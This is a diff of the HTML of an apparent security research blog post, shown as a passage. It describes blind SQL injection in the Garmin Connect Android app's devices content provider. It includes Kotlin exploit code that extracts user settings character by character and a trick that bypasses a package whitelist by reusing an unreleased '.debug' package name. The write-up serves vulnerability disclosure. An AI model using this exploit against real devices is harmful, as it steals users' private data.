 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;=&#39;&#34;</span><span class="p">);</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="n">strArrSplit</span><span class="o">[</span><span class="n">0</span><span class="o">]</span><span class="p">);</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;&#39;&#34;</span><span class="p">);</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w"> </span><span class="k">else</span><span class="w"> </span><span class="p">{</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34; IN(&#34;</span><span class="p">);</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="k">while</span><span class="w"> </span><span class="p">(</span><span class="n">i12</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">strArrSplit</span><span class="p">.</span><span class="na">length</span><span class="p">)</span><span class="w"> </span><span class="p">{</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;&#39;&#34;</span><span class="p">);</span><span class="w">
@@ -473,7 +529,7 @@ For clarity, I’ll show all the intermediate requests using <code>adb</code>.
 </span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="p">}</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">}</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="n">sb2</span><span class="p">.</span><span class="na">append</span><span class="p">(</span><span class="s">&#34;)&#34;</span><span class="p">);</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w">
 </span></span></span></code></pre></div><p>This logic allows the provider to handle URIs like <code>content://com.garmin.android.apps.connectmobile.contentprovider.devices/devices/product_nbrs/2158,2159</code>. The provider then turns that into a query that uses the <code>IN</code> operator:</p>
 <div class="highlight"><pre tabindex="0" class="chroma"><code class="language-sql" data-lang="sql"><span class="line"><span class="cl"><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">devices</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">product_nbr</span><span class="w"> </span><span class="k">IN</span><span class="p">(</span><span class="s1">&#39;2158&#39;</span><span class="p">,</span><span class="s1">&#39;2159&#39;</span><span class="p">)</span><span class="w"> </span><span class="k">ORDER</span><span class="w"> </span><span class="k">BY</span><span class="w"> </span><span class="n">is_connected</span><span class="w"> </span><span class="k">desc</span><span class="p">,</span><span class="w"> </span><span class="n">last_connected_timestamp</span><span class="w"> </span><span class="k">desc</span><span class="w">
 </span></span></span></code></pre></div><p>Do we even need to say that this adds unnecessary chaos and turns the payload into an escaping nightmare? This limitation also affected how data could be extracted, and it narrowed the list of workable techniques. In the end, the base payload used to communicate with the provider looks like this:</p>
@@ -497,21 +553,21 @@ For clarity, I’ll show all the intermediate requests using <code>adb</code>.
 </span></span><span class="line"><span class="cl">    <span class="nd">@SuppressLint</span><span class="p">(</span><span class="s2">&#34;Range&#34;</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="k">fun</span> <span class="nf">startAttack</span><span class="p">():</span> <span class="n">Flow</span><span class="p">&lt;</span><span class="n">String</span><span class="p">&gt;</span> <span class="p">=</span> <span class="n">flow</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="k">val</span> <span class="py">data</span> <span class="p">=</span> <span class="n">mutableListOf</span><span class="p">&lt;</span><span class="n">String</span><span class="p">&gt;()</span>
-</span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">sequenceIdx</span> <span class="p">=</span> <span class="m">0</span>
+</span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">sequenceIdx</span> <span class="p">=</span> <span class="mi">0</span>
 </span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">productNbr</span> <span class="p">=</span> <span class="s2">&#34;&#34;</span>
 </span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">payload</span><span class="p">:</span> <span class="n">String</span>
 </span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">uri</span><span class="p">:</span> <span class="n">Uri</span>
 </span></span><span class="line"><span class="cl">        <span class="k">var</span> <span class="py">nextChar</span><span class="p">:</span> <span class="n">Char</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">        <span class="c1">// Query to extract existing product number
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="n">context</span><span class="p">.</span><span class="n">contentResolver</span><span class="p">.</span><span class="n">query</span><span class="p">(</span>
+</span></span></span><span class="line"><span class="cl">        <span class="n">context</span><span class="p">.</span><span class="n">contentResolver</span><span class="p">.</span><span class="n">query</span><span class="p">(</span>
 </span></span><span class="line"><span class="cl">            <span class="nc">Uri</span><span class="p">.</span><span class="n">parse</span><span class="p">(</span><span class="s2">&#34;content://com.garmin.android.apps.connectmobile.contentprovider.devices/devices&#34;</span><span class="p">),</span>
 </span></span><span class="line"><span class="cl">            <span class="k">null</span><span class="p">,</span>
 </span></span><span class="line"><span class="cl">            <span class="k">null</span><span class="p">,</span>
 </span></span><span class="line"><span class="cl">            <span class="k">null</span><span class="p">,</span>
 </span></span><span class="line"><span class="cl">            <span class="k">null</span>
 </span></span><span class="line"><span class="cl">        <span class="p">)</span><span class="o">?.</span><span class="n">let</span> <span class="p">{</span> <span class="n">cursor</span> <span class="o">-&gt;</span>
-</span></span><span class="line"><span class="cl">            <span class="k">if</span> <span class="p">(</span><span class="n">cursor</span><span class="p">.</span><span class="n">count</span> <span class="o">==</span> <span class="m">0</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="k">if</span> <span class="p">(</span><span class="n">cursor</span><span class="p">.</span><span class="n">count</span> <span class="o">==</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">                <span class="k">return</span><span class="nd">@flow</span>
 </span></span><span class="line"><span class="cl">            <span class="p">}</span>
 </span></span><span class="line"><span class="cl">            <span class="n">cursor</span><span class="p">.</span><span class="n">moveToFirst</span><span class="p">()</span>
@@ -519,8 +575,8 @@ For clarity, I’ll show all the intermediate requests using <code>adb</code>.
 </span></span><span class="line"><span class="cl">        <span class="p">}</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">        <span class="c1">// Series of queries to exfiltrate all user settings
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>        <span class="k">for</span> <span class="p">(</span><span class="n">i</span> <span class="k">in</span> <span class="m">0.</span><span class="p">.</span><span class="m">1544</span><span class="p">)</span> <span class="p">{</span>
-</span></span><span class="line"><span class="cl">            <span class="k">if</span> <span class="p">(</span><span class="n">i</span> <span class="p">%</span> <span class="m">200</span> <span class="o">==</span> <span class="m">0</span><span class="p">)</span> <span class="p">{</span>
+</span></span></span><span class="line"><span class="cl">        <span class="k">for</span> <span class="p">(</span><span class="n">i</span> <span class="k">in</span> <span class="mi">0</span><span class="o">..</span><span class="mi">1544</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">            <span class="k">if</span> <span class="p">(</span><span class="n">i</span> <span class="p">%</span> <span class="mi">200</span> <span class="o">==</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">                <span class="nc">Log</span><span class="p">.</span><span class="n">d</span><span class="p">(</span><span class="n">TAG</span><span class="p">,</span> <span class="s2">&#34;Partially extracted data: </span><span class="si">${data.joinToString(separator = &#34;&#34;)}</span><span class="s2">&#34;</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">                <span class="n">emit</span><span class="p">(</span><span class="k">data</span><span class="p">.</span><span class="n">joinToString</span><span class="p">(</span><span class="n">separator</span> <span class="p">=</span> <span class="s2">&#34;&#34;</span><span class="p">))</span>
 </span></span><span class="line"><span class="cl">            <span class="p">}</span>
@@ -534,7 +590,7 @@ For clarity, I’ll show all the intermediate requests using <code>adb</code>.
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">                <span class="k">if</span> <span class="p">(</span><span class="n">query</span><span class="p">(</span><span class="n">uri</span><span class="p">))</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">                    <span class="k">data</span><span class="p">.</span><span class="n">add</span><span class="p">(</span><span class="n">nextChar</span><span class="p">.</span><span class="n">toString</span><span class="p">())</span>
-</span></span><span class="line"><span class="cl">                    <span class="n">sequenceIdx</span> <span class="p">=</span> <span class="m">0</span>
+</span></span><span class="line"><span class="cl">                    <span class="n">sequenceIdx</span> <span class="p">=</span> <span class="mi">0</span>
 </span></span><span class="line"><span class="cl">                    <span class="k">break</span>
 </span></span><span class="line"><span class="cl">                <span class="p">}</span>
 </span></span><span class="line"><span class="cl">                <span class="n">sequenceIdx</span><span class="o">++</span>
@@ -551,7 +607,7 @@ For clarity, I’ll show all the intermediate requests using <code>adb</code>.
 </span></span><span class="line"><span class="cl">                <span class="n">cursor</span> <span class="p">=</span> <span class="n">context</span><span class="p">.</span><span class="n">contentResolver</span><span class="p">.</span><span class="n">query</span><span class="p">(</span><span class="n">uri</span><span class="p">,</span> <span class="k">null</span><span class="p">,</span> <span class="k">null</span><span class="p">,</span> <span class="k">null</span><span class="p">,</span> <span class="k">null</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">                <span class="k">if</span> <span class="p">(</span><span class="n">cursor</span> <span class="o">!=</span> <span class="k">null</span><span class="p">)</span> <span class="p">{</span>
-</span></span><span class="line"><span class="cl">                    <span class="k">return</span><span class="nd">@withContext</span> <span class="n">cursor</span><span class="p">.</span><span class="n">count</span> <span class="p">&gt;</span> <span class="m">0</span>
+</span></span><span class="line"><span class="cl">                    <span class="k">return</span><span class="nd">@withContext</span> <span class="n">cursor</span><span class="p">.</span><span class="n">count</span> <span class="p">&gt;</span> <span class="mi">0</span>
 </span></span><span class="line"><span class="cl">                <span class="p">}</span> <span class="k">else</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">                    <span class="k">return</span><span class="nd">@withContext</span> <span class="k">false</span>
 </span></span><span class="line"><span class="cl">                <span class="p">}</span>
@@ -578,27 +634,31 @@ For clarity, I’ll show all the intermediate requests using <code>adb</code>.
 </span></span></code></pre></div><p>To keep the exploit code simple, I decided not to implement a separate injection to retrieve the size of the extracted data. Instead, I took the size I captured and hard-coded it as the constant <code>1544</code>.</p>
 <p>While the exploit runs, the logs show which queries are being executed against the mobile app’s database:
 
+  
 
-<div class="box" >
-  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
     <div class="img">
       <img itemprop="thumbnail" src="/img/injection-for-an-athlete/db-logs.png" alt="/img/injection-for-an-athlete/db-logs.png"/>
     </div>
-    <a href="/img/injection-for-an-athlete/db-logs.png" itemprop="contentUrl"></a>
+    <a href="/img/injection-for-an-athlete/db-logs.png" itemprop="contentUrl" target="_blank"></a>
   </figure>
 </div>
+
 
 Additionally, the exploit itself writes logs separately:
 
+  
 
-<div class="box" >
-  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+<div class="box fancy-figure caption-position-bottom" >
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
     <div class="img">
       <img itemprop="thumbnail" src="/img/injection-for-an-athlete/exploit-logs.png" alt="/img/injection-for-an-athlete/exploit-logs.png"/>
     </div>
-    <a href="/img/injection-for-an-athlete/exploit-logs.png" itemprop="contentUrl"></a>
+    <a href="/img/injection-for-an-athlete/exploit-logs.png" itemprop="contentUrl" target="_blank"></a>
   </figure>
 </div>
+
 </p>
 <p>For clarity, the extracted data is also displayed in the exploit application’s user interface:</p>
 <div class="highlight"><pre tabindex="0" class="chroma"><code class="language-kotlin" data-lang="kotlin"><span class="line"><span class="cl"><span class="k">class</span> <span class="nc">MainActivity</span> <span class="p">:</span> <span class="n">ComponentActivity</span><span class="p">()</span> <span class="p">{</span>
@@ -633,24 +693,26 @@ Additionally, the exploit itself writes logs separately:
 </span></span><span class="line"><span class="cl">    <span class="n">Column</span><span class="p">(</span>
 </span></span><span class="line"><span class="cl">        <span class="n">modifier</span> <span class="p">=</span> <span class="n">modifier</span>
 </span></span><span class="line"><span class="cl">            <span class="p">.</span><span class="n">verticalScroll</span><span class="p">(</span><span class="n">scrollState</span><span class="p">)</span>
-</span></span><span class="line"><span class="cl">            <span class="p">.</span><span class="n">padding</span><span class="p">(</span><span class="m">16.</span><span class="n">dp</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="p">.</span><span class="n">padding</span><span class="p">(</span><span class="mi">16</span><span class="p">.</span><span class="n">dp</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="p">)</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">        <span class="n">Text</span><span class="p">(</span>
 </span></span><span class="line"><span class="cl">            <span class="n">text</span> <span class="p">=</span> <span class="s2">&#34;Hello Garmin!</span><span class="se">\n\n</span><span class="si">$extractedData</span><span class="s2">&#34;</span><span class="p">,</span>
-</span></span><span class="line"><span class="cl">            <span class="n">modifier</span> <span class="p">=</span> <span class="nc">Modifier</span><span class="p">.</span><span class="n">padding</span><span class="p">(</span><span class="m">8.</span><span class="n">dp</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="n">modifier</span> <span class="p">=</span> <span class="nc">Modifier</span><span class="p">.</span><span class="n">padding</span><span class="p">(</span><span class="mi">8</span><span class="p">.</span><span class="n">dp</span><span class="p">)</span>
 </span></span><span class="line"><span class="cl">        <span class="p">)</span>
 </span></span><span class="line"><span class="cl">    <span class="p">}</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
 </span></span></code></pre></div>
+  
 
-<div class="box" style="max-width:40%">
-  <figure  itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
+<div class="box fancy-figure caption-position-bottom" style="max-width:40%">
+  <figure itemprop="associatedMedia" itemscope itemtype="http://schema.org/ImageObject">
     <div class="img">
       <img itemprop="thumbnail" src="/img/injection-for-an-athlete/app-data.png" alt="/img/injection-for-an-athlete/app-data.png"/>
     </div>
-    <a href="/img/injection-for-an-athlete/app-data.png" itemprop="contentUrl"></a>
+    <a href="/img/injection-for-an-athlete/app-data.png" itemprop="contentUrl" target="_blank"></a>
   </figure>
 </div>
+
 
 <h2 id="but-that-wasnt-the-end-of-the-story">But that wasn’t the end of the story.</h2>
 <p>After putting together all the artifacts for the report, I realized the version of the application I had analyzed wasn’t current. In fact, it was an entire major release behind. Everything described above was done on version <code>4.73.3</code>, while the latest public release at the time was <code>5.14</code>. Expecting the worst, I installed the new version and ran the exploit against it. As you might guess, it didn’t work. I wasn’t ready to walk away, so I dropped the new binary into a decompiler and started looking at what had changed.</p>
@@ -665,66 +727,84 @@ Additionally, the exploit itself writes logs separately:
 </span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="p">}</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="p">}</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="kc">false</span><span class="p">;</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="p">}</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="p">...</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="n">String</span><span class="w"> </span><span class="n">callingPackage</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">getCallingPackage</span><span class="p">();</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="n">c15128a</span><span class="p">.</span><span class="na">getClass</span><span class="p">();</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">C15128a</span><span class="p">.</span><span class="na">m18185a</span><span class="p">(</span><span class="n">callingPackage</span><span class="p">)</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="o">!</span><span class="n">TextUtils</span><span class="p">.</span><span class="na">isEmpty</span><span class="p">(</span><span class="n">str</span><span class="p">))</span><span class="w"> </span><span class="p">{</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">...</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="n">String</span><span class="w"> </span><span class="n">callingPackage</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">getCallingPackage</span><span class="p">();</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="n">c15128a</span><span class="p">.</span><span class="na">getClass</span><span class="p">();</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">C15128a</span><span class="p">.</span><span class="na">m18185a</span><span class="p">(</span><span class="n">callingPackage</span><span class="p">)</span><span class="w"> </span><span class="o">&amp;&amp;</span><span class="w"> </span><span class="o">!</span><span class="n">TextUtils</span><span class="p">.</span><span class="na">isEmpty</span><span class="p">(</span><span class="n">str</span><span class="p">))</span><span class="w"> </span><span class="p">{</span><span class="w">
 </span></span></span><span class="line"><span class="cl"><span class="w">	</span><span class="c1">// Do dangerous things</span><span class="w">
-</span></span></span><span class="line"><span class="cl"><span class="w"></span><span class="p">}</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="p">}</span><span class="w">
 </span></span></span></code></pre></div><p>There were no additional checks. In practice, bypassing this validation only required renaming the exploit package to any identifier in the whitelist. At the time of analysis, it looked like this:</p>
 <div class="highlight"><pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">[&#34;com.garmin.android.apps.connectmobile&#34;,&#34;com.garmin.android.apps.dive&#34;,&#34;com.garmin.android.apps.explore&#34;,&#34;com.garmin.android.apps.explore.develop&#34;,&#34;com.garmin.android.apps.golf&#34;,&#34;com.garmin.android.apps.messenger&#34;,&#34;com.garmin.android.apps.virb&#34;,&#34;com.garmin.android.apps.vivokid&#34;,&#34;com.garmin.android.driveapp.dezl&#34;,&#34;com.garmin.android.marine&#34;,&#34;com.garmin.connectiq&#34;,&#34;tacx.android&#34;,&#34;com.garmin.android.apps.gccm&#34;,&#34;com.garmin.android.apps.shotview&#34;,&#34;com.garmin.android.apps.shotview.debug&#34;,&#34;com.garmin.android.apps.shotview.release&#34;]
 </span></span></code></pre></div><p>Along with legitimate package names that really do exist on Google Play, I also found a couple of apps with a <code>.debug</code> suffix. That clearly indicates internal debug builds that are not meant to be released publicly. This creates a problem. An attacker could reuse one of those names and even publish an app under it. For testing, I changed the exploit package name to: <code>com.garmin.android.apps.shotview.debug</code>, and it worked without any issues. The app once again started showing data pulled through the injection. That confirmed the core vulnerability was still present, and the work wasn’t wasted.</p>
+          
+          
 
+
+        
         
 
         
             <hr/>
             <section id="social-share">
-              <div class="list-inline footer-links">
+              <div class="footer-links">
                 
 
-<div class="share-box" aria-hidden="true">
-    <ul class="share">
+<div class="share-box" role="region">
+    <ul class="share" aria-label="Social sharing" role="list">
       
-      <li>
-        <a href="//twitter.com/share?url=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;text=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0&amp;via=" target="_blank" title="Share on Twitter">
-          <i class="fab fa-twitter"></i>
+      <li role="listitem">
+        <a href="//twitter.com/share?url=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;text=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0&amp;via=" target="_blank" rel="noopener noreferrer" title="Share on Twitter">
+          <i class="fab fa-twitter" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on Twitter</span>
         </a>
       </li>
-  
+
       
-      <li>
-        <a href="//www.facebook.com/sharer/sharer.php?u=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f" target="_blank" title="Share on Facebook">
-          <i class="fab fa-facebook"></i>
+      <li role="listitem">
+        <a href="//www.facebook.com/sharer/sharer.php?u=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f" target="_blank" rel="noopener noreferrer" title="Share on Facebook">
+          <i class="fab fa-facebook" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on Facebook</span>
         </a>
       </li>
-  
+
       
-      <li>
-        <a href="//reddit.com/submit?url=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;title=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" title="Share on Reddit">
-          <i class="fab fa-reddit"></i>
+      <li role="listitem">
+        <a href="//reddit.com/submit?url=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;title=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" rel="noopener noreferrer" title="Share on Reddit">
+          <i class="fab fa-reddit" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on Reddit</span>
         </a>
       </li>
-  
+
       
-      <li>
-        <a href="//www.linkedin.com/shareArticle?url=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;title=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" title="Share on LinkedIn">
-          <i class="fab fa-linkedin"></i>
+      <li role="listitem">
+        <a href="//www.linkedin.com/shareArticle?url=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;title=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" rel="noopener noreferrer" title="Share on LinkedIn">
+          <i class="fab fa-linkedin" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on LinkedIn</span>
         </a>
       </li>
-  
+
       
-      <li>
-        <a href="//www.stumbleupon.com/submit?url=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;title=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" title="Share on StumbleUpon">
-          <i class="fab fa-stumbleupon"></i>
+      <li role="listitem">
+        <a href="//www.stumbleupon.com/submit?url=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;title=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" rel="noopener noreferrer" title="Share on StumbleUpon">
+          <i class="fab fa-stumbleupon" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on StumbleUpon</span>
         </a>
       </li>
-  
+
       
-      <li>
-        <a href="//www.pinterest.com/pin/create/button/?url=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;description=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" title="Share on Pinterest">
-          <i class="fab fa-pinterest"></i>
+      <li role="listitem">
+        <a href="//www.pinterest.com/pin/create/button/?url=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;description=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" target="_blank" rel="noopener noreferrer" title="Share on Pinterest">
+          <i class="fab fa-pinterest" aria-hidden="true"></i>
+          <span class="visually-hidden">Share on Pinterest</span>
+        </a>
+      </li>
+
+      
+      <li role="listitem">
+        <a href="mailto:?body=https%3a%2f%2ffi5t.xyz%2fen%2fposts%2finjection-for-an-athlete%2f&amp;subject=%d0%98%d0%bd%d1%8a%d0%b5%d0%ba%d1%86%d0%b8%d1%8f%20%d0%b4%d0%bb%d1%8f%20%d0%b0%d1%82%d0%bb%d0%b5%d1%82%d0%b0" title="Share via email">
+          <i class="fab fa-at" aria-hidden="true"></i>
+          <span class="visually-hidden">Share via email</span>
         </a>
       </li>
     </ul>
@@ -736,19 +816,28 @@ Additionally, the exploit itself writes logs separately:
         
 
         
-          
-
-          
         
       </article>
 
       
-        <ul class="pager blog-pager">
+        
+          <a href="https://fi5t.xyz/en/posts/evolution-of-vulnerabilities-in-android-apps/" class="nav-side-arrow nav-side-prev" title="Evolution of vulnerabilities in Android apps" aria-label="Previous Post: Evolution of vulnerabilities in Android apps">
+            <i class="fas fa-chevron-left"></i>
+          </a>
+        
+        
+        <ul class="post-pager blog-post-pager">
           
-            <li class="previous">
-              <a href="https://fi5t.xyz/en/posts/evolution-of-vulnerabilities-in-android-apps/" data-toggle="tooltip" data-placement="top" title="Evolution of vulnerabilities in Android apps">&larr; Previous Post</a>
+            <li class="pager-prev">
+              <a href="https://fi5t.xyz/en/posts/evolution-of-vulnerabilities-in-android-apps/" data-bs-toggle="tooltip" data-bs-placement="top" title="Evolution of vulnerabilities in Android apps"><i class="fas fa-chevron-left"></i> Previous Post</a>
             </li>
           
+          <li class="pager-center">
+            
+
+          </li>
+          
+            <li class="pager-next"></li>
           
         </ul>
       
@@ -756,38 +845,107 @@ Additionally, the exploit itself writes logs separately:
 
       
 
+      <div class="toc-wrapper" id="toc-wrapper" data-toc-mode="headings">
+  <div class="toc-panel" id="toc-panel" role="dialog" aria-label="Table of contents">
+    <div class="toc-header">
+      <span class="toc-title">Table of Contents</span>
+      <button class="toc-close" id="toc-close" aria-label="Close table of contents">&times;</button>
+    </div>
+    <nav class="toc-body"><nav id="TableOfContents">
+  <ul>
+    <li><a href="#ssoprovider">SSOProvider</a></li>
+    <li><a href="#devicesprovider">DevicesProvider</a></li>
+    <li><a href="#exploitation-of-a-vulnerability">Exploitation of a vulnerability</a></li>
+    <li><a href="#but-that-wasnt-the-end-of-the-story">But that wasn’t the end of the story.</a></li>
+  </ul>
+</nav></nav>
+  </div>
+  <div class="toc-backdrop" id="toc-backdrop"></div>
+</div>
+
     </div>
   </div>
 </div>
 
-      <footer>
+    
+      
+<footer>
   <div class="container">
     
     <div class="row">
-      <div class="col-lg-8 col-lg-offset-2 col-md-10 col-md-offset-1">
+      <div class="col-md-10 offset-md-1">
         <ul class="list-inline text-center footer-links">
           
-              <li>
-		
-		  <a href="https://github.com/Fi5t" title="GitHub">
-		
-                  <span class="fa-stack fa-lg">
-                    <i class="fas fa-circle fa-stack-2x"></i>
-                    <i class="fab fa-github fa-stack-1x fa-inverse"></i>
-                  </span>
-                </a>
-              </li>
-              <li>
-		
-		  <a href="https://www.youtube.com/c/AndroidGuards" title="Youtube">
+          
+          
+              <li class="list-inline-item" >
+		  <a rel="noopener noreferrer" href="https://github.com/Fi5t" title="GitHub" aria-label="GitHub">
 		
                   <span class="fa-stack fa-lg">
                     <i class="fas fa-circle fa-stack-2x"></i>
-                    <i class="fab fa-youtube fa-stack-1x fa-inverse"></i>
+                    <i class="fab fa-github fa-stack-1x fa-inverse" aria-hidden="true"></i>
                   </span>
                 </a>
               </li>
           
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+              <li class="list-inline-item" >
+		  <a rel="noopener noreferrer" href="https://www.youtube.com/c/AndroidGuards" title="Youtube" aria-label="Youtube">
+		
+                  <span class="fa-stack fa-lg">
+                    <i class="fas fa-circle fa-stack-2x"></i>
+                    <i class="fab fa-youtube fa-stack-1x fa-inverse" aria-hidden="true"></i>
+                  </span>
+                </a>
+              </li>
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          
+          <li class="list-inline-item">
+            <a href="/en/index.xml" title="RSS">
+              <span class="fa-stack fa-lg">
